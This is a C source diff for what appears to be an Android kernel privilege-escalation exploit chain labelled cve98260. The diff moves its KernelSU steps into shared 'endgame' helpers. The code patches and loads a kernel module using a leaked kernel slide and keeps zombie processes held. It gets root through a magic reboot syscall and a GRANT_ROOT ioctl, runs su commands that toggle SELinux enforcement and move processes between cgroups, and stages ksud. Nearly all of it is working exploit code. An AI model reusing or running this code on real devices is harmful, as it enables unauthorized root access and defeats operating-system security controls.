@@ -70,6 +70,7 @@
 #include "trace_ids.h"
 #include "lifecycle.h"
 #include "ksu_child.h"
+#include "ksu_endgame.h"
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -716,8 +717,6 @@ static long now_ms(void)
     return (long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
 }
 
-static int ksu_su_cmd(const char *cmd, char *out, size_t outsz);
-
 static int cgroup_move(pid_t pid)
 {
     char b[16];
@@ -785,7 +784,7 @@ static void cgroup_detach(void)
         snprintf(cmd, sizeof(cmd),
                  "echo %d > /sys/fs/cgroup/cgroup.procs", (int)me);
 
-    if (ksu_su_cmd(cmd, out, sizeof(out)) == 0)
+    if (ksu_endgame_su_cmd(cmd, out, sizeof(out)) == 0)
         logf("[life] cgroup detach worker=%d keeper=%d\n",
              (int)me, (int)keeper);
     else
@@ -2170,46 +2169,306 @@ static int ko_memfd_create_above(int lowest)
  * the unlink makes a failed patch fail closed instead of falling back to a
  * stale file.
  */
-static int ksu_prepare_module(void)
+static int ksu_self_dir(char *out, size_t cap)
 {
-    const char *ko = getenv("CVE_KSU_KO");
-    const char *po = getenv("CVE_KSU_PATCHED");
-    const char *sy = getenv("CVE_KSU_SYMS");
-    const char *kr = getenv("CVE_KREL");
-    char sbuf[32];
-    char *av[7];
-    struct stat stb;
+    ssize_t n = readlink("/proc/self/exe", out, cap - 1);
+    char *slash;
 
-    if (!ko || !*ko || !po || !*po || !sy || !*sy || !kr || !*kr) {
-        logf("[-] KSU env missing\n");
+    if (n <= 0)
+        return -1;
+    out[n] = 0;
+    slash = strrchr(out, '/');
+    if (!slash)
+        return -1;
+    *slash = 0;
+    return 0;
+}
+
+/* android<ver>-<major>.<minor> from uname -r, e.g. android16-6.12. */
+static int ksu_kmi(const char *release, char *out, size_t cap)
+{
+    const char *a = strstr(release, "-android");
+    int android = 0, major = 0, minor = 0;
+
+    if (!a || sscanf(a, "-android%d-%d.%d", &android, &major, &minor) != 3)
+        return -1;
+    snprintf(out, cap, "android%d-%d.%d", android, major, minor);
+    return 0;
+}
+
+static int ksu_copy_file(const char *src, const char *dst, int mode)
+{
+    unsigned char buf[65536];
+    int in = open(src, O_RDONLY | O_CLOEXEC);
+    int out;
+    ssize_t n;
+
+    if (in < 0)
+        return -1;
+    out = open(dst, O_CREAT | O_TRUNC | O_WRONLY | O_CLOEXEC, mode);
+    if (out < 0) {
+        close(in);
         return -1;
     }
-    if (unlink(po) != 0 && errno != ENOENT) {
-        logf("[-] ksu: cannot remove stale %s errno=%d\n", po, errno);
+    while ((n = read(in, buf, sizeof(buf))) > 0) {
+        unsigned char *p = buf;
+        ssize_t left = n;
+
+        while (left > 0) {
+            ssize_t w = write(out, p, (size_t)left);
+
+            if (w <= 0) {
+                close(in);
+                close(out);
+                return -1;
+            }
+            p += w;
+            left -= w;
+        }
+    }
+    close(in);
+    close(out);
+    if (n < 0)
+        return -1;
+    chmod(dst, mode);
+    return 0;
+}
+
+static int ksu_run_argv(char *const av[], char *out, size_t cap, long timeout_ms)
+{
+    int op[2] = { -1, -1 };
+    pid_t p;
+    long dl;
+    size_t used = 0;
+    int st = -1;
+
+    if (out && cap) {
+        if (pipe(op) != 0)
+            return -1;
+    }
+    p = fork();
+    if (p == 0) {
+        if (op[1] >= 0) {
+            dup2(op[1], STDOUT_FILENO);
+            dup2(op[1], STDERR_FILENO);
+            close(op[0]);
+            close(op[1]);
+        }
+        execv(av[0], av);
+        _exit(127);
+    }
+    if (p < 0)
+        return -1;
+    if (op[1] >= 0)
+        close(op[1]);
+    if (op[0] >= 0)
+        fcntl(op[0], F_SETFL, O_NONBLOCK);
+    dl = now_ms() + timeout_ms;
+    while (now_ms() < dl) {
+        int w = waitpid(p, &st, WNOHANG);
+
+        if (w == p)
+            break;
+        if (op[0] >= 0 && out && used + 1 < cap) {
+            ssize_t r = read(op[0], out + used, cap - 1 - used);
+
+            if (r > 0)
+                used += (size_t)r;
+        } else if (op[0] >= 0) {
+            char tmp[512];
+
+            (void)!read(op[0], tmp, sizeof(tmp));
+        }
+        usleep(20000);
+    }
+    if (st < 0 || !WIFEXITED(st)) {
+        kill(p, SIGKILL);
+        waitpid(p, &st, 0);
+        if (op[0] >= 0)
+            close(op[0]);
+        if (out && cap)
+            out[used] = 0;
         return -1;
     }
-    snprintf(sbuf, sizeof(sbuf), "%#llx", g_slide);
-    av[0] = (char *)"ko_patch";
-    av[1] = (char *)ko;
-    av[2] = (char *)po;
-    av[3] = (char *)sy;
-    av[4] = sbuf;
-    av[5] = (char *)kr;
-    av[6] = NULL;
-    logf("[ksu] ko_patch before evict slide=%s release=%s\n", sbuf, kr);
-    if (ko_patch_cli(6, av) != 0) {
-        logf("[-] ko_patch failed\n");
+    if (op[0] >= 0) {
+        for (;;) {
+            ssize_t r;
+
+            if (out && used + 1 < cap) {
+                r = read(op[0], out + used, cap - 1 - used);
+                if (r <= 0)
+                    break;
+                used += (size_t)r;
+            } else {
+                char tmp[512];
+
+                if (read(op[0], tmp, sizeof(tmp)) <= 0)
+                    break;
+            }
+        }
+        close(op[0]);
+    }
+    if (out && cap)
+        out[used] = 0;
+    return WEXITSTATUS(st);
+}
+
+/*
+ * Shared endgame materialization for the 98260 path: locate the manager,
+ * verify the pinned module hash, stage ksud, and patch the module for this
+ * boot.  Replaces the manager/ksud/hash/syms shell logic in run.sh.
+ */
+static int ksu_materialize_98260(void)
+{
+    char dir[512], krel[256], kmi[64], kver_safe[256];
+    char modbuf[1024], symbuf[1024], hashbuf[65], relbuf[128];
+    char patched[700], ksud[700];
+    const char *module = NULL, *syms = NULL;
+    const char *want_pkg, *want_lib;
+    int want_appid = 0;
+    struct ksu_endgame_config cfg;
+    struct stat stb;
+    struct utsname u;
+
+    if (ksu_self_dir(dir, sizeof(dir)) != 0)
+        snprintf(dir, sizeof(dir), "/data/local/tmp/weback/assets");
+    if (uname(&u) != 0)
+        return -1;
+    snprintf(krel, sizeof(krel), "%s", u.release);
+    if (ksu_kmi(krel, kmi, sizeof(kmi)) != 0) {
+        logf("[-] ksu: cannot derive KMI from %s\n", krel);
         return -1;
     }
-    if (stat(po, &stb) != 0) {
-        logf("[-] ksu: stat %s failed errno=%d\n", po, errno);
+    {
+        /* uname -v is the version string; use it for the specific syms table. */
+        size_t i, n = strlen(u.version);
+
+        for (i = 0; i < n && i + 1 < sizeof(kver_safe); i++) {
+            char c = u.version[i];
+
+            kver_safe[i] = (c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') ||
+                           (c >= '0' && c <= '9') || c == '.' || c == '-' ||
+                           c == '_' ? c : '_';
+        }
+        kver_safe[i] = 0;
+    }
+
+    snprintf(relbuf, sizeof(relbuf), "ksu-ko/%s_kernelsu.ko", kmi);
+    snprintf(modbuf, sizeof(modbuf), "%s/%s", dir, relbuf);
+    if (access(modbuf, R_OK) == 0)
+        module = modbuf;
+
+    snprintf(symbuf, sizeof(symbuf), "%s/ko-syms-%s__%s.txt", dir, krel,
+             kver_safe);
+    if (access(symbuf, R_OK) == 0)
+        syms = symbuf;
+    else {
+        snprintf(symbuf, sizeof(symbuf), "%s/ko-syms-%s.txt", dir, krel);
+        if (access(symbuf, R_OK) == 0)
+            syms = symbuf;
+    }
+    if (!syms) {
+        logf("[-] ksu: missing ko-syms for %s\n", krel);
+        return -1;
+    }
+
+    snprintf(patched, sizeof(patched), "%s/ksu-patched.ko", dir);
+    snprintf(ksud, sizeof(ksud), "%s/ksud", dir);
+    {
+        const char *e = getenv("CVE_KSU_PATCHED");
+
+        if (e && *e)
+            snprintf(patched, sizeof(patched), "%s", e);
+        e = getenv("CVE_KSUD");
+        if (e && *e)
+            snprintf(ksud, sizeof(ksud), "%s", e);
+    }
+
+    want_pkg = getenv("CVE_KSU_MANAGER");
+    want_lib = getenv("CVE_KSU_MANAGER_LIB");
+    {
+        const char *ae = getenv("CVE_KSU_MANAGER_APPID");
+
+        if (ae && *ae)
+            want_appid = atoi(ae);
+    }
+
+    if (!module) {
+        /* No bundled module for this KMI: extract the manager's own image. */
+        char apk[1024], lib[1024];
+        int appid = want_appid;
+
+        if (ksu_endgame_find_manager(want_pkg && *want_pkg ? want_pkg : NULL,
+                                     want_lib && *want_lib ? want_lib : NULL,
+                                     want_appid, apk, sizeof(apk), lib,
+                                     sizeof(lib), &appid) != 0) {
+            logf("[-] ksu: no manager and no bundled module for %s\n", kmi);
+            return -1;
+        }
+        if (ksu_copy_file(lib, ksud, 0755) != 0) {
+            logf("[-] ksu: cannot stage ksud at %s\n", ksud);
+            return -1;
+        }
+        {
+            char *av[] = { (char *)ksud, (char *)"debug",
+                           (char *)"extract-binary", (char *)relbuf,
+                           (char *)modbuf, NULL };
+            char out[256];
+
+            if (ksu_run_argv(av, out, sizeof(out), 30000) != 0 ||
+                access(modbuf, R_OK) != 0) {
+                logf("[-] ksu: extract module failed: %s\n", out);
+                return -1;
+            }
+        }
+        module = modbuf;
+    }
+
+    {
+        char manifest[700];
+
+        snprintf(manifest, sizeof(manifest), "%s/module-hashes.txt", dir);
+        if (ksu_endgame_lookup_hash(manifest, relbuf, hashbuf) != 0) {
+            logf("[-] ksu: missing module hash for %s\n", relbuf);
+            return -1;
+        }
+    }
+
+    cfg.module = module;
+    cfg.module_sha256 = hashbuf;
+    cfg.syms = syms;
+    cfg.release = krel;
+    cfg.patched = patched;
+    cfg.ksud = ksud;
+    cfg.manager_pkg = want_pkg && *want_pkg ? want_pkg : NULL;
+    cfg.manager_lib = want_lib && *want_lib ? want_lib : NULL;
+    cfg.manager_appid = want_appid;
+    cfg.slide = g_slide;
+    cfg.disable_modules = 0;
+
+    setenv("CVE_KSU_KO", module, 1);
+    setenv("CVE_KSU_SYMS", syms, 1);
+    setenv("CVE_KREL", krel, 1);
+    setenv("CVE_KSUD", ksud, 1);
+    setenv("CVE_KSU_PATCHED", patched, 1);
+    setenv("CVE_KSU_MODE", "1", 1);
+
+    if (ksu_endgame_materialize(&cfg) != 0)
+        return -1;
+    if (stat(patched, &stb) != 0) {
+        logf("[-] ksu: stat %s failed errno=%d\n", patched, errno);
         return -1;
     }
     logf("[ksu] module prepared %s size=%llu mtime=%lld\n",
-         po, (unsigned long long)stb.st_size, (long long)stb.st_mtime);
-    if (g_ko_memfd >= 0 && ko_memfd_load(po) != 0)
+         patched, (unsigned long long)stb.st_size, (long long)stb.st_mtime);
+    if (g_ko_memfd >= 0 && ko_memfd_load(patched) != 0)
         logf("[!] ksu: memfd load failed; finit path remains\n");
     return 0;
+}
+
+static int ksu_prepare_module(void)
+{
+    return ksu_materialize_98260();
 }
 
 /*
@@ -3075,144 +3334,30 @@ int cve98260_wait(int shell_mode)
 
 static int ksu_grant_root(void)
 {
-    int fd = -1;
-    long rc, g;
-
-    errno = 0;
-    rc = syscall(SYS_reboot, KSU_MAGIC1, KSU_MAGIC2, 0, &fd);
-    logf("[ksu] grant fd: rc=%ld errno=%d fd=%d\n", rc, errno, fd);
-    if (fd < 0)
-        return -1;
-    errno = 0;
-    g = ioctl(fd, KSU_IOCTL_GRANT_ROOT, 0);
-    logf("[ksu] GRANT_ROOT rc=%ld errno=%d uid=%d euid=%d\n",
-           g, errno, getuid(), geteuid());
-    close(fd);
-    return (int)g;
+    return ksu_endgame_grant_root();
 }
 
 /* /proc/modules has a live kernelsu module (not just a stale entry). */
 static int ksu_module_live(void)
 {
-    FILE *f = fopen("/proc/modules", "r");
-    char line[256];
-    int live = 0;
-
-    if (!f)
-        return 0;
-    while (fgets(line, sizeof(line), f)) {
-        if (!strncmp(line, "kernelsu ", 9)) {
-            live = 1;
-            break;
-        }
-    }
-    fclose(f);
-    return live;
+    return ksu_endgame_module_live();
 }
 
 /*
- * Run a command through the existing KernelSU su channel.  Exec
- * /system/bin/su directly rather than through PATH: on a boot where the bind
- * view is absent but /data/adb/ksud exists, the KernelSU execve hook can
- * still redirect the path; a PATH lookup would fail before execve.
- *
- * Returns 0 when the child exits 0; the caller checks the output for the
- * ksu SELinux domain where that matters.  A missing /data/adb/ksud, an
- * unallowlisted shell, or a module loaded without allow_shell=1 all return
- * -1, which selects the GRANT_ROOT bootstrap path.
- */
-static int ksu_su_cmd(const char *cmd, char *out, size_t outsz)
-{
-    int pfd[2];
-    pid_t p;
-    size_t used = 0;
-    int st = 0;
-    int timed_out = 0;
-    struct pollfd pf;
-
-    if (outsz)
-        out[0] = 0;
-    if (pipe(pfd) < 0)
-        return -1;
-    p = fork();
-    if (p < 0) {
-        close(pfd[0]);
-        close(pfd[1]);
-        return -1;
-    }
-    if (p == 0) {
-        char *const av[] = {
-            (char *)"su", (char *)"-c", (char *)cmd, NULL
-        };
-
-        dup2(pfd[1], STDOUT_FILENO);
-        dup2(pfd[1], STDERR_FILENO);
-        close(pfd[0]);
-        close(pfd[1]);
-        execve("/system/bin/su", av, (char *const *)cve_child_env());
-        _exit(127);
-    }
-    close(pfd[1]);
-    pf.fd = pfd[0];
-    pf.events = POLLIN;
-    pf.revents = 0;
-    if (poll(&pf, 1, 5000) <= 0) {
-        timed_out = 1;
-    } else {
-        ssize_t n;
-
-        while ((n = read(pfd[0], out + used,
-                         outsz > used + 1 ? outsz - used - 1 : 0)) > 0) {
-            used += (size_t)n;
-            if (!outsz || used + 1 >= outsz)
-                break;
-        }
-    }
-    close(pfd[0]);
-    if (timed_out)
-        kill(p, SIGKILL);
-    waitpid(p, &st, 0);
-    if (outsz)
-        out[used < outsz ? used : outsz - 1] = 0;
-    if (timed_out)
-        return -1;
-    if (!WIFEXITED(st) || WEXITSTATUS(st) != 0)
-        return -1;
-    g_root_ok = 1;
-    return 0;
-}
-
-/* root_stage normally restores enforcing; do it through the working su. */
-static void ksu_restore_enforcing(void)
-{
-    char out[128];
-
-    if (ksu_su_cmd("echo 1 > /sys/fs/selinux/enforce", out,
-                   sizeof(out)) == 0)
-        logf("[ksu] selinux enforcing restored via su\n");
-    else
-        logf("[!] selinux enforcing restore failed: %s\n", out);
-}
-
-/*
- * Run root_stage from a fresh child.  The parent must stay alive: it still
- * owns any failed-plant zombies, and a shell that inherit them may reap them
- * and panic the kernel.  waitpid() targets only the script child.
+ * Run the shared ksud install + feature policy from a fresh child.  The
+ * parent must stay alive: it still owns any failed-plant zombies, and a
+ * shell that inherits them may reap them and panic the kernel.
  */
 static int ksu_run_stage(void)
 {
-    const char *script = getenv("CVE_ROOT_SCRIPT");
     pid_t p;
     int st = 0;
 
-    if (!script || !*script)
-        return -1;
     p = fork();
     if (p == 0) {
-        char *const av[] = { (char *)"sh", (char *)script, NULL };
+        int rc = ksu_endgame_stage_install();
 
-        execve("/system/bin/sh", av, (char *const *)cve_child_env());
-        _exit(127);
+        _exit(rc == 0 ? 0 : 1);
     }
     if (p < 0 || waitpid(p, &st, 0) != p)
         return -1;
@@ -3228,6 +3373,29 @@ static int cve98260_worker_main(int argc, char **argv)
 
     setvbuf(stdout, NULL, _IONBF, 0);
     if (argc > 1 && !strcmp(argv[1], "ksugrant")) {
+        char dir[512], ksud[700], apk[1024], lib[1024];
+        const char *mgr = getenv("CVE_KSU_MANAGER");
+        const char *libenv = getenv("CVE_KSU_MANAGER_LIB");
+        const char *ae = getenv("CVE_KSU_MANAGER_APPID");
+        int appid = ae && *ae ? atoi(ae) : 0;
+
+        if (ksu_self_dir(dir, sizeof(dir)) != 0)
+            snprintf(dir, sizeof(dir), "/data/local/tmp/weback/assets");
+        snprintf(ksud, sizeof(ksud), "%s/ksud", dir);
+        if (ksu_endgame_find_manager(mgr && *mgr ? mgr : NULL,
+                                     libenv && *libenv ? libenv : NULL,
+                                     appid, apk, sizeof(apk), lib, sizeof(lib),
+                                     &appid) != 0) {
+            logf("[-] no KernelSU manager/libksud.so found\n");
+            return 1;
+        }
+        if (ksu_copy_file(lib, ksud, 0755) != 0) {
+            logf("[-] cannot stage ksud at %s\n", ksud);
+            return 1;
+        }
+        ksu_endgame_set_ksud(ksud);
+        if (mgr && *mgr)
+            ksu_endgame_set_manager(mgr);
         if (ksu_grant_root() != 0 || geteuid() != 0) {
             logf("[-] KernelSU grant failed\n");
             return 1;
@@ -3235,7 +3403,7 @@ static int cve98260_worker_main(int argc, char **argv)
         {
             int st = ksu_run_stage();
 
-            logf("[ksu] root_stage status=%#x\n", st);
+            logf("[ksu] stage status=%#x\n", st);
             logf("%s\n", st == 0 ? "KSU_CHAIN_OK" : "KSU_CHAIN_FAIL");
             return st == 0 ? 0 : 1;
         }
@@ -3386,7 +3554,6 @@ static int cve98260_worker_main(int argc, char **argv)
     ensure_raw();
 
     if (ksu_mode && !strcmp(ksu_mode, "1")) {
-        const char *ko, *po, *sy, *kr;
         struct plant_res r;
         struct child_report rep;
         ssize_t rn = -1;
@@ -3419,37 +3586,11 @@ static int cve98260_worker_main(int argc, char **argv)
         }
 
         if (!ksu_prepared) {
-            ko = getenv("CVE_KSU_KO");
-            po = getenv("CVE_KSU_PATCHED");
-            sy = getenv("CVE_KSU_SYMS");
-            kr = getenv("CVE_KREL");
-            if (!ko || !po || !sy || !kr) {
-                logf("[-] KSU env missing\n");
+            if (ksu_materialize_98260() != 0) {
+                logf("[-] ksu materialize failed\n");
                 if (g_held)
-                    park_forever("ksu env missing; held zombies");
+                    park_forever("ksu materialize failed; held zombies");
                 return 1;
-            }
-            {
-                char sbuf[32];
-                char *av[7];
-
-                snprintf(sbuf, sizeof(sbuf), "%#llx", g_slide);
-                av[0] = (char *)"ko_patch";
-                av[1] = (char *)ko;
-                av[2] = (char *)po;
-                av[3] = (char *)sy;
-                av[4] = sbuf;
-                av[5] = (char *)kr;
-                av[6] = NULL;
-                logf("[ksu] ko_patch slide=%s release=%s\n", sbuf, kr);
-                if (ko_patch_cli(6, av) != 0) {
-                    logf("[-] ko_patch failed\n");
-                    if (g_held)
-                        park_forever("ko_patch failed; held zombies");
-                    return 1;
-                }
-                if (g_ko_memfd >= 0)
-                    (void)ko_memfd_load(po);
             }
         }
 
@@ -3700,65 +3841,30 @@ static int cve98260_worker_main(int argc, char **argv)
         }
 
         {
-            char probe[512] = {0};
-            int pr = ksu_su_cmd("id", probe, sizeof(probe));
+            int fr = ksu_endgame_finish();
 
-            probe[strcspn(probe, "\r\n")] = '\0';
-            if (pr == 0 && strstr(probe, "u:r:ksu:s0")) {
-                logf("[ksu] userspace already usable; skip "
-                       "GRANT_ROOT/root_stage (su -c id: %s)\n", probe);
-                if (g_held)
-                    cgroup_detach();
-                ksu_restore_enforcing();
-                log_worker_stat();
-                if (g_held)
-                    logf("KSU_CHAIN_HELD\n");
-                g_status_sent = 1;
-                logf("KSU_CHAIN_OK\n");
-                if (g_held)
-                    park_forever("userspace already usable; held zombies");
-                return 0;
-            }
-            logf("[ksu] su probe failed rc=%d out=%s\n", pr, probe);
-            logf("[ksu] userspace unavailable; GRANT_ROOT bootstrap\n");
-        }
-
-        if (ksu_grant_root() != 0 || geteuid() != 0) {
-            logf("[-] GRANT_ROOT bootstrap failed; install /data/adb/ksud "
-                   "manually (ksud install) and rerun\n");
-            if (g_held)
-                park_forever("GRANT_ROOT failed; held zombies");
-            logf("KSU_CHAIN_FAIL\n");
-            return 1;
-        }
-        g_root_ok = 1;
-        if (g_held)
-            cgroup_detach();
-        logf("[ksu] KSU root, running root_stage (bootstrap path)\n");
-        {
-            int st = ksu_run_stage();
-
-            logf("[ksu] root_stage status=%#x\n", st);
-            if (st != 0) {
-                logf("[-] root_stage failed; check /data/adb/ksud and "
-                       "root_stage.log\n");
+            if (fr != 0) {
+                logf("[-] endgame failed; check /data/adb/ksud and logs\n");
                 log_worker_stat();
                 if (g_held)
                     logf("KSU_CHAIN_HELD\n");
                 g_status_sent = 1;
                 logf("KSU_CHAIN_FAIL\n");
                 if (g_held)
-                    park_forever("root_stage failed; held zombies");
+                    park_forever("endgame failed; held zombies");
                 return 1;
             }
+            g_root_ok = 1;
+            if (g_held)
+                cgroup_detach();
             log_worker_stat();
             if (g_held)
                 logf("KSU_CHAIN_HELD\n");
             g_status_sent = 1;
-            logf("%s\n", st == 0 ? "KSU_CHAIN_OK" : "KSU_CHAIN_FAIL");
+            logf("KSU_CHAIN_OK\n");
             if (g_held)
-                park_forever("root_stage done; failed-plant zombies held");
-            return st == 0 ? 0 : 1;
+                park_forever("endgame done; failed-plant zombies held");
+            return 0;
         }
     }
 
